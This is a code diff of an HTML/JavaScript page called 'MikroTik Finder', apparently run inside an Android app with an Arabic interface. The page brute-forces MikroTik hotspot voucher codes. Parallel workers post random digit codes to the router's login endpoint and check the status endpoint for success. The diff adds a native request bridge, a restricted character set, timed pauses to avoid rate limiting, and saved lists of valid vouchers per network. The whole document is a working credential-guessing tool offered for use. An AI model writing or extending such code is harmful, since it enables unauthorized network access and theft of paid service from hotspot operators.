@@ -4,24 +4,32 @@
 <meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>MikroTik Finder</title>
 <style>
 body { background: radial-gradient(circle at top, #1a1a2e, #0f0f1a); color: #e0e0e0; font-family: sans-serif; margin: 0; padding: 15px; }
-.card { background: rgba(255,255,255,0.05); border: 1px solid #00ffff50; border-radius: 12px; padding: 15px; margin-bottom: 12px; }
+.card { background: rgba(255,255,255,0.05); border: 1px solid #00ffff50; border-radius: 12px; padding: 15px; margin-bottom: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.5); }
 input[type="text"], input[type="number"] { width: 100%; padding: 10px; margin: 6px 0; background: rgba(0,0,0,0.3); border: 1px solid #00ffff50; color: #fff; border-radius: 8px; box-sizing: border-box; }
 button { background: linear-gradient(45deg, #00b4db, #0083b0); border: none; color: white; padding: 12px; border-radius: 8px; font-weight: bold; cursor: pointer; width: 100%; margin-top: 8px; }
 .valid-item { background: rgba(0,255,0,0.15); border: 1px solid #00ff00; padding: 8px; border-radius: 6px; margin-bottom: 6px; font-size: 14px; }
+.dev-panel { background: #111; border: 1px solid #333; padding: 10px; font-family: monospace; font-size: 11px; height: 100px; overflow-y: auto; color: #0f0; }
 </style>
 </head>
 <body>
-<div style="text-align:center; font-size:22px; color:#00ffff; margin-bottom:15px;">MikroTik Finder</div>
+<div style="text-align:center; font-size:22px; color:#00ffff; margin-bottom:15px;">⚡ MikroTik Finder ⚡</div>
 <div class="card">
-<label>رابط الشبكة:</label><div style="display:flex; gap:8px;"><input type="text" id="url" placeholder="http://192.168.88.1" style="flex:1;"><button onclick="verify()" style="width:70px;">تحقق</button></div>
+<label>رابط الشبكة:</label>
+<div style="display:flex; gap:8px;">
+<input type="text" id="url" placeholder="http://192.168.88.1" style="flex:1;">
+<button onclick="Android.openLogin(document.getElementById('url').value)" style="width:80px; background:#555;">دخول</button>
+</div>
+<label>اسم الشبكة (لحفظ السجل):</label><input type="text" id="netname" value="default">
 <label>البادئة:</label><input type="text" id="prefix">
 <label>اللاحقة:</label><input type="text" id="suffix">
 <label>عدد الأرقام:</label><input type="number" id="digits" value="6">
 <label>عدد المحاولات:</label><input type="number" id="attempts" value="10000">
+<label>الأرقام المسموحة (اتركه فارغاً للكل):</label><input type="text" id="allowed" placeholder="12345">
 </div>
 <div class="card">
 <label>التوازي: <span id="pVal">10</span></label><input type="range" id="parallel" min="1" max="20" value="10" style="width:100%;" oninput="pVal.innerText=this.value">
 <label>الانتظار (ثانية): <span id="wVal">0.5</span></label><input type="range" id="wait" min="0.1" max="2.0" step="0.1" value="0.5" style="width:100%;" oninput="wVal.innerText=this.value">
+<label style="display:block; margin-top:10px;"><input type="checkbox" id="relax"> وضع الاسترخاء (3s كل 50 محاولة)</label>
 </div>
 <div class="card">
 <button id="startBtn" onclick="start()" style="background:#38ef7d; color:#000;">▶ ابدأ</button>
@@ -31,17 +39,124 @@ button { background: linear-gradient(45deg, #00b4db, #0083b0); border: none; col
 <div class="card" id="stats" style="display:none; text-align:center;">
 <div>المحاولات: <span id="statAtt" style="color:#00ffff;">0</span></div>
 <div>الكرت: <span id="statCur" style="color:#ffff00;">---</span></div>
+<div>الحالة: <span id="statStatus" style="color:#0f0;">جاهز</span></div>
 </div>
 <div class="card"><div style="color:#00ff00; font-weight:bold; margin-bottom:10px;">آخر 8 كروت:</div><div id="validList"></div></div>
+<div class="card"><div style="color:#aaa; font-size:12px; margin-bottom:5px;">أدوات المطورين (السجل):</div><div class="dev-panel" id="devLog"></div></div>
+
 <script>
-let isRunning=false, isPaused=false, total=0, max=10000;
+let isRunning=false, isPaused=false, total=0, max=10000, activeWorkers=0;
+let reqCounter = 0, callbacks = {};
 const sleep=ms=>new Promise(r=>setTimeout(r,ms));
-async function verify(){let u=document.getElementById('url').value.trim().replace(/\/$/,"");if(!u)return alert("أدخل الرابط");try{let r=await fetch(u+"/status?var=callBack");let d=await r.json();if(d.logged_in==='true'&&d.username)alert("مسجل: "+d.username);else alert("جاهز");}catch(e){alert("فشل الاتصال");}}
-async function tryV(u,v){let f=new URLSearchParams();f.append("username",v);f.append("password","");f.append("dst",u+"/");try{await fetch(u+"/login",{method:'POST',body:f,redirect:'manual'});await sleep(300);let r=await fetch(u+"/status?var=callBack");let d=await r.json();if(d.logged_in==='true'&&d.username===v)return true;}catch(e){}return false;}
-async function worker(u,pre,suf,d,w){while(isRunning&&total<max){if(isPaused){await sleep(500);continue;}let v=pre;for(let i=0;i<d;i++)v+="0123456789"[Math.floor(Math.random()*10)];v+=suf;document.getElementById('statCur').innerText=v;total++;document.getElementById('statAtt').innerText=total;if(await tryV(u,v)){let div=document.createElement('div');div.className='valid-item';div.innerHTML="✅ "+v;let l=document.getElementById('validList');l.prepend(div);if(l.children.length>8)l.removeChild(l.lastChild);}await sleep(w+Math.random()*200);}}
-function start(){let u=document.getElementById('url').value.trim().replace(/\/$/,"");if(!u)return alert("أدخل الرابط");isRunning=true;isPaused=false;total=0;let pre=document.getElementById('prefix').value,suf=document.getElementById('suffix').value,d=parseInt(document.getElementById('digits').value)||6;max=parseInt(document.getElementById('attempts').value)||10000;let p=parseInt(document.getElementById('parallel').value),w=parseFloat(document.getElementById('wait').value);document.getElementById('startBtn').disabled=true;document.getElementById('pauseBtn').disabled=false;document.getElementById('stats').style.display='block';for(let i=0;i<p;i++)worker(u,pre,suf,d,w*1000);}
-function togglePause(){isPaused=!isPaused;document.getElementById('pauseBtn').innerText=isPaused?"▶ استئناف":"⏸ إيقاف";}
-function stop(){isRunning=false;document.getElementById('startBtn').disabled=false;document.getElementById('pauseBtn').disabled=true;}
+
+window.onNativeResponse = function(reqId, data) {
+    if(callbacks[reqId]) { callbacks[reqId](data); delete callbacks[reqId]; }
+};
+function nativeFetch(url, method, data) {
+    return new Promise(resolve => {
+        let id = "req_" + (++reqCounter);
+        callbacks[id] = resolve;
+        if (method === "GET") Android.sendRequest(url, "GET", "", id);
+        else Android.sendRequest(url, "POST", data, id);
+    });
+}
+
+function logDev(msg) {
+    let el = document.getElementById('devLog');
+    el.innerHTML += msg + "<br>";
+    el.scrollTop = el.scrollHeight;
+}
+
+function loadHistory(net) {
+    let list = JSON.parse(localStorage.getItem("history_"+net) || "[]");
+    document.getElementById('validList').innerHTML = "";
+    list.slice(-8).reverse().forEach(v => {
+        let div = document.createElement('div'); div.className = 'valid-item';
+        div.innerHTML = `✅ ${v}`; document.getElementById('validList').appendChild(div);
+    });
+}
+function saveHistory(net, voucher) {
+    let list = JSON.parse(localStorage.getItem("history_"+net) || "[]");
+    if(!list.includes(voucher)) list.push(voucher);
+    localStorage.setItem("history_"+net, JSON.stringify(list));
+    loadHistory(net);
+}
+
+async function tryVoucher(url, voucher, net) {
+    let statusUrl = url + "/status?var=callBack";
+    let loginUrl = url + "/login";
+    
+    let before = await nativeFetch(statusUrl, "GET", "");
+    let beforeData = {}; try { beforeData = JSON.parse(before); } catch(e){}
+    let beforeUptime = beforeData.uptime || "";
+
+    let postRes = await nativeFetch(loginUrl, "POST", voucher);
+    await sleep(300);
+    
+    for(let i=0; i<3; i++) {
+        let st = await nativeFetch(statusUrl, "GET", "");
+        let d = {}; try { d = JSON.parse(st); } catch(e){}
+        
+        if (d.logged_in === 'true' && d.username === voucher) return true;
+        if (d.logged_in === 'true' && d.uptime !== beforeUptime && d.uptime && d.uptime !== "-") return true;
+        await sleep(150);
+    }
+    return false;
+}
+
+async function worker(url, pre, suf, d, allowed, w, relax, net) {
+    while(isRunning && total < max) {
+        if(isPaused) { await sleep(500); continue; }
+        let v = pre;
+        let charset = allowed || "0123456789";
+        for(let i=0; i<d; i++) v += charset[Math.floor(Math.random()*charset.length)];
+        v += suf;
+        
+        document.getElementById('statCur').innerText = v;
+        total++; document.getElementById('statAtt').innerText = total;
+
+        if(await tryVoucher(url, v, net)) {
+            logDev("✅ Success: " + v);
+            saveHistory(net, v);
+            Android.showNotification(v);
+        }
+        await sleep(w + Math.random()*200);
+        if(relax && total % 50 === 0) { document.getElementById('statStatus').innerText = "استرخاء 3s"; await sleep(3000); document.getElementById('statStatus').innerText = "جاري التخمين..."; }
+    }
+    activeWorkers--;
+}
+
+function start() {
+    let url = document.getElementById('url').value.trim().replace(/\/$/,"");
+    if(!url) return alert("أدخل الرابط");
+    let net = document.getElementById('netname').value.trim() || "default";
+    loadHistory(net);
+    
+    isRunning=true; isPaused=false; total=0; activeWorkers=0;
+    document.getElementById('startBtn').disabled=true; document.getElementById('pauseBtn').disabled=false;
+    document.getElementById('stats').style.display='block'; document.getElementById('statStatus').innerText="جاري التخمين...";
+    
+    let pre = document.getElementById('prefix').value, suf = document.getElementById('suffix').value;
+    let d = parseInt(document.getElementById('digits').value) || 6;
+    max = parseInt(document.getElementById('attempts').value) || 10000;
+    let allowed = document.getElementById('allowed').value.trim();
+    let p = parseInt(document.getElementById('parallel').value);
+    let w = parseFloat(document.getElementById('wait').value);
+    let relax = document.getElementById('relax').checked;
+    
+    logDev("Starting " + p + " workers on " + url);
+    for(let i=0; i<p; i++) { activeWorkers++; worker(url, pre, suf, d, allowed, w*1000, relax, net); }
+}
+
+function togglePause() {
+    isPaused=!isPaused;
+    document.getElementById('pauseBtn').innerText = isPaused ? "▶ استئناف" : "⏸ إيقاف";
+    document.getElementById('statStatus').innerText = isPaused ? "متوقف مؤقتاً" : "جاري التخمين...";
+}
+function stop() {
+    isRunning=false; document.getElementById('startBtn').disabled=false;
+    document.getElementById('pauseBtn').disabled=true; document.getElementById('statStatus').innerText="تم الإيقاف";
+}
 </script>
 </body>
 </html>
